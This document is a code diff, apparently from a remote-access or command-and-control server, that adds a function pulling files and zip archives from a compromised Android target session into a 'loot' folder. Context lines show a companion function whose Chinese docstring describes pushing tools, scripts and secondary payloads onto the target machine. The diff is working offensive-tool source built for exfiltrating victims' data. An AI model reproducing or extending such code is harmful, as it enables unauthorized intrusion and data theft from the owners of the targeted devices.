@@ -181,6 +181,52 @@ def grab_and_pull(srv, session_id, patterns, root="", max_mb=50, timeout=600):
     return got
 
 
+def grab_android(srv, session_id, path, timeout=600):
+    """Android 的 grab 直接回传 zip/单文件字节，不落临时 zip 路径。"""
+    tid = srv.task(session_id, "grab", {"path": path})
+    status, blob = _wait_task(srv, tid, timeout=timeout)
+    if status != 2:
+        raise TransferError("打包失败: %s" % blob.decode("utf-8", "replace").strip()[:400])
+    meta, body = _split_header(blob)
+    base = os.path.basename((path or "").rstrip("/\\")) or "android_grab"
+    fname = _safe_name(base)
+    count = 1
+    is_zip = len(body) >= 4 and body[:4] == b"PK\x03\x04"
+    if is_zip:
+        fname = _safe_name(base + ".zip")
+        try:
+            import io
+            import zipfile
+            with zipfile.ZipFile(io.BytesIO(body)) as zf:
+                count = len(zf.namelist())
+        except Exception:
+            pass
+    elif meta.get("name"):
+        fname = _safe_name(meta.get("name"))
+    os.makedirs(srv.cfg.loot_dir, exist_ok=True)
+    dst = _unique_path(srv.cfg.loot_dir, fname)
+    with open(dst, "wb") as fh:
+        fh.write(body)
+    got = {"saved": dst, "name": os.path.basename(dst), "size": len(body),
+           "sha256": hashlib.sha256(body).hexdigest(), "remote": path,
+           "task_id": tid, "count": count}
+    if is_zip:
+        try:
+            import zipfile
+            outdir = os.path.splitext(dst)[0]
+            os.makedirs(outdir, exist_ok=True)
+            with zipfile.ZipFile(dst) as zf:
+                for member in zf.namelist():
+                    target = os.path.normpath(os.path.join(outdir, member))
+                    if not target.startswith(os.path.normpath(outdir) + os.sep):
+                        continue
+                    zf.extract(member, outdir)
+            got["extracted_to"] = outdir
+        except Exception as exc:
+            got["extract_error"] = str(exc)
+    return got
+
+
 # -------------------------------------------------------------- 本地推送 --
 def push_local(srv, session_id, local_path, remote_path, timeout=180):
     """把本地文件写到目标机。适合投递工具、脚本、二次载荷。"""
